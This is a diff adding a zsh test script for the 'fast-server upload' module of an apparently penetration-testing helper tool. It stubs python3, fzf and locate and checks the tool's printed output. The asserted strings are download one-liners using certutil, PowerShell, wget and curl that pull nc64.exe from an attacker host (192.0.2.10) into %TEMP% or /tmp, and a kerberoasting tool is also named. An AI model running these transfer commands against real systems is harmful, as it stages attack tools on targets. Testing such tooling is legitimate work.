@@ -1,0 +1,181 @@
+#!/usr/bin/env zsh
+set -eu
+
+root="${0:A:h:h:h}"
+tmp_dir="$(mktemp -d)"
+socket="${tmp_dir}/tmux.sock"
+trap 'tmux -S "$socket" kill-server 2>/dev/null || true; command rm -rf -- "$tmp_dir"' EXIT
+mkdir -p "${tmp_dir}/bin" "${tmp_dir}/www" "${tmp_dir}/tools" "${tmp_dir}/state"
+
+print -r -- 'fake-exe-content' >"${tmp_dir}/www/nc64.exe"
+print -r -- 'kerberoast-linux-binary' >"${tmp_dir}/tools/kerberoast-linux"
+
+# Fake python3: port-check mode (-c CODE PORT) honors II_FS_FREE_PORTS and
+# II_FS_DENIED_PORTS; http.server mode logs its arguments.
+print -rl -- \
+  '#!/usr/bin/env sh' \
+  'if [ "$1" = "-c" ]; then' \
+  '  port="$3"' \
+  '  case " ${II_FS_FREE_PORTS:-} " in *" $port "*) exit 0 ;; esac' \
+  '  case " ${II_FS_DENIED_PORTS:-} " in *" $port "*) exit 3 ;; esac' \
+  '  exit 2' \
+  'fi' \
+  'printf "%s\n" "$*" >>"${II_FS_SERVER_LOG:-/dev/null}"' \
+  'exit 0' \
+  >"${tmp_dir}/bin/python3"
+chmod +x "${tmp_dir}/bin/python3"
+
+# Fake fzf: picker mode emits ACTION then the line containing II_TEST_SELECT;
+# actions can be queued one per call in II_FS_FZF_ACTIONS_FILE. Locate mode
+# (prompt "ii locate> ") selects the line containing II_FS_LOCATE_SELECT.
+print -rl -- \
+  '#!/usr/bin/env sh' \
+  'printf "%s\n" "$@" >"$II_FZF_ARGS_LOG"' \
+  'locate_mode=0' \
+  'for a in "$@"; do' \
+  '  case "$a" in --prompt="ii locate> ") locate_mode=1 ;; esac' \
+  'done' \
+  'if [ "$locate_mode" = 1 ]; then' \
+  '  awk -v s="${II_FS_LOCATE_SELECT:-}" "index(\$0, s) { print; exit }"' \
+  '  exit 0' \
+  'fi' \
+  'if [ -n "${II_FS_FZF_ACTIONS_FILE:-}" ] && [ -f "$II_FS_FZF_ACTIONS_FILE" ]; then' \
+  '  action="$(head -n 1 -- "$II_FS_FZF_ACTIONS_FILE")"' \
+  '  tail -n +2 -- "$II_FS_FZF_ACTIONS_FILE" >"$II_FS_FZF_ACTIONS_FILE.next"' \
+  '  mv -- "$II_FS_FZF_ACTIONS_FILE.next" "$II_FS_FZF_ACTIONS_FILE"' \
+  'else' \
+  '  action="${II_FS_FZF_ACTION:-enter}"' \
+  'fi' \
+  '[ "$action" = "quit" ] && exit 1' \
+  'line="$(awk -v s="${II_TEST_SELECT:-}" "index(\$0, s) { print; exit }")"' \
+  'printf "%s\n%s\n" "$action" "$line"' \
+  >"${tmp_dir}/bin/fzf"
+chmod +x "${tmp_dir}/bin/fzf"
+
+print -rl -- '#!/usr/bin/env sh' 'cat "${II_FS_LOCATE_RESULTS:-/dev/null}"' \
+  >"${tmp_dir}/bin/locate"
+chmod +x "${tmp_dir}/bin/locate"
+
+export PATH="${tmp_dir}/bin:${PATH}"
+export II_CONFIG_FILE=/dev/null
+export II_COLOR=never
+export NO_COLOR=1
+export II_MODULE_DIR="${root}/src/module"
+export II_FS_STATE_DIR="${tmp_dir}/state"
+export II_FS_SERVER_LOG="${tmp_dir}/server.log"
+export II_FZF_ARGS_LOG="${tmp_dir}/fzf.args"
+export lhost=192.0.2.10
+source "${root}/src/zsh/ii.plugin.zsh"
+
+# 1. Basic cmd upload: default rdir %TEMP%, port 80, server args logged.
+II_FS_FREE_PORTS='80' ii m fast-server upload --shell cmd \
+  --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t1.out"
+grep -Fx '[ Windows ]' "${tmp_dir}/t1.out"
+grep -Fx "certutil.exe -urlcache -split -f \"http://192.0.2.10:80/nc64.exe\" \"%TEMP%\\nc64.exe\"" "${tmp_dir}/t1.out"
+grep -Fx "powershell.exe -NoProfile -Command \"Invoke-WebRequest -UseBasicParsing -Uri 'http://192.0.2.10:80/nc64.exe' -OutFile '%TEMP%\\nc64.exe'\"" "${tmp_dir}/t1.out"
+grep -Fx "serving ${tmp_dir}/www on 0.0.0.0:80 (Ctrl-C to stop)" "${tmp_dir}/t1.out"
+grep -F '80 --bind 0.0.0.0 --directory' "${tmp_dir}/server.log"
+
+# 2. Port scan falls through occupied ports to the first free one.
+II_FS_FREE_PORTS='84' ii m fast-server upload --shell cmd \
+  --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t2.out"
+grep -Fx "certutil.exe -urlcache -split -f \"http://192.0.2.10:84/nc64.exe\" \"%TEMP%\\nc64.exe\"" "${tmp_dir}/t2.out"
+
+# 3. All ports occupied fails with the reason list.
+set +e
+II_FS_FREE_PORTS='' ii m fast-server upload --shell cmd \
+  --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t3.out" 2>"${tmp_dir}/t3.err"
+t3_status=$?
+set -e
+[[ "$t3_status" == 1 ]]
+grep -Fx 'ii: fast-server: no free port in 80-84 (80 in use, 81 in use, 82 in use, 83 in use, 84 in use)' "${tmp_dir}/t3.err"
+
+# 4. Explicit lport wins; explicit lport in use fails without fallback.
+II_FS_FREE_PORTS='443' ii m fast-server upload --shell cmd \
+  --lfile "${tmp_dir}/www/nc64.exe" --lport 443 >"${tmp_dir}/t4.out"
+grep -Fx "certutil.exe -urlcache -split -f \"http://192.0.2.10:443/nc64.exe\" \"%TEMP%\\nc64.exe\"" "${tmp_dir}/t4.out"
+set +e
+II_FS_FREE_PORTS='' ii m fast-server upload --shell cmd \
+  --lfile "${tmp_dir}/www/nc64.exe" --lport 80 >"${tmp_dir}/t4b.out" 2>"${tmp_dir}/t4b.err"
+t4b_status=$?
+set -e
+[[ "$t4b_status" == 1 ]]
+grep -Fx 'ii: fast-server: port 80 is already in use' "${tmp_dir}/t4b.err"
+
+# 5. Powershell default rdir uses $env:temp with a PS-expanding double quote.
+II_FS_FREE_PORTS='80' ii m fast-server upload --shell powershell \
+  --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t5.out"
+grep -Fx '[ PowerShell ]' "${tmp_dir}/t5.out"
+grep -Fx "Invoke-WebRequest -UseBasicParsing -Uri 'http://192.0.2.10:80/nc64.exe' -OutFile \"\$env:temp\\nc64.exe\"" "${tmp_dir}/t5.out"
+
+# 6. Bash default rdir uses /tmp with forward slashes.
+II_FS_FREE_PORTS='80' ii m fast-server upload --shell bash \
+  --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t6.out"
+grep -Fx '[ Bash ]' "${tmp_dir}/t6.out"
+grep -Fx "wget \"http://192.0.2.10:80/nc64.exe\" -O \"/tmp/nc64.exe\"" "${tmp_dir}/t6.out"
+grep -Fx "curl -L \"http://192.0.2.10:80/nc64.exe\" -o \"/tmp/nc64.exe\"" "${tmp_dir}/t6.out"
+
+# 7. Missing lhost fails before any port work.
+unset lhost
+set +e
+II_FS_FREE_PORTS='80' ii m fast-server upload --shell cmd \
+  --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t7.out" 2>"${tmp_dir}/t7.err"
+t7_status=$?
+set -e
+[[ "$t7_status" == 1 ]]
+grep -Fx 'ii: fast-server: lhost is not set; use ii s lhost <ip>' "${tmp_dir}/t7.err"
+
+# 8. lhost falls back to the live tmux session value.
+tmux -f /dev/null -S "$socket" new-session -d -s fast-server 'sleep 30'
+tmux -S "$socket" set-environment ii_lhost tmux-ip
+export TMUX="${socket},1,0"
+II_FS_FREE_PORTS='80' ii m fast-server upload --shell cmd \
+  --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t8.out"
+grep -Fx "certutil.exe -urlcache -split -f \"http://tmux-ip:80/nc64.exe\" \"%TEMP%\\nc64.exe\"" "${tmp_dir}/t8.out"
+unset TMUX
+export lhost=192.0.2.10
+
+# 9. Picker selects a saved bin entry; fzf interface is pinned.
+printf 'nc64 exe\t%s/www/nc64.exe\n' "$tmp_dir" >"${tmp_dir}/state/bins.tsv"
+II_FS_FREE_PORTS='80' II_TEST_SELECT='nc64 exe' \
+  ii m fast-server upload --shell cmd >"${tmp_dir}/t9.out"
+grep -Fx "certutil.exe -urlcache -split -f \"http://192.0.2.10:80/nc64.exe\" \"%TEMP%\\nc64.exe\"" "${tmp_dir}/t9.out"
+grep -Fx -- '--expect=enter,a,e,d' "$II_FZF_ARGS_LOG"
+
+# 10. Picker keyword runs locate and selects from its results.
+printf '%s\n' "${tmp_dir}/tools/kerberoast-linux" "${tmp_dir}/tools/other.exe" \
+  >"${tmp_dir}/locate.results"
+II_FS_FREE_PORTS='80' II_TEST_SELECT='kerberoas' II_FS_LOCATE_SELECT='kerberoast-linux' \
+  II_FS_LOCATE_RESULTS="${tmp_dir}/locate.results" \
+  ii m fast-server upload --shell cmd >"${tmp_dir}/t10.out"
+grep -Fx "serving ${tmp_dir}/tools on 0.0.0.0:80 (Ctrl-C to stop)" "${tmp_dir}/t10.out"
+
+# 11. Picker add action stores a new bin, then selects it.
+printf 'a\nenter\n' >"${tmp_dir}/fzf.actions"
+II_FS_FREE_PORTS='80' II_TEST_SELECT='mytool' \
+  II_FS_FZF_ACTIONS_FILE="${tmp_dir}/fzf.actions" \
+  II_FS_PROMPTS=$'mytool\n'"${tmp_dir}"/www/nc64.exe \
+  ii m fast-server upload --shell cmd --rdir '%TEMP%' >"${tmp_dir}/t11.out"
+unset II_FS_PROMPTS
+grep -Fx "certutil.exe -urlcache -split -f \"http://192.0.2.10:80/nc64.exe\" \"%TEMP%\\nc64.exe\"" "${tmp_dir}/t11.out"
+grep -F -- $'mytool\t'"${tmp_dir}"/www/nc64.exe "${tmp_dir}/state/bins.tsv"
+
+# 12. Download is reserved but not implemented yet.
+set +e
+ii m fast-server download >"${tmp_dir}/t12.out" 2>"${tmp_dir}/t12.err"
+t12_status=$?
+set -e
+[[ "$t12_status" == 2 ]]
+grep -Fx 'ii: fast-server: download is not implemented yet' "${tmp_dir}/t12.err"
+
+# 13. No subcommand prints module usage; unknown options fail with status 2.
+ii m fast-server >"${tmp_dir}/t13.out"
+grep -Fx 'usage: ii m fast-server upload --shell (cmd|powershell|bash) [--lfile PATH] [--rdir DIR] [--lport N]' "${tmp_dir}/t13.out"
+set +e
+ii m fast-server upload --shell cmd --bogus >"${tmp_dir}/t14.out" 2>"${tmp_dir}/t14.err"
+t14_status=$?
+set -e
+[[ "$t14_status" == 2 ]]
+grep -Fx 'ii: fast-server: unknown upload option: --bogus' "${tmp_dir}/t14.err"
+
+print 'fast-server upload contract passed'
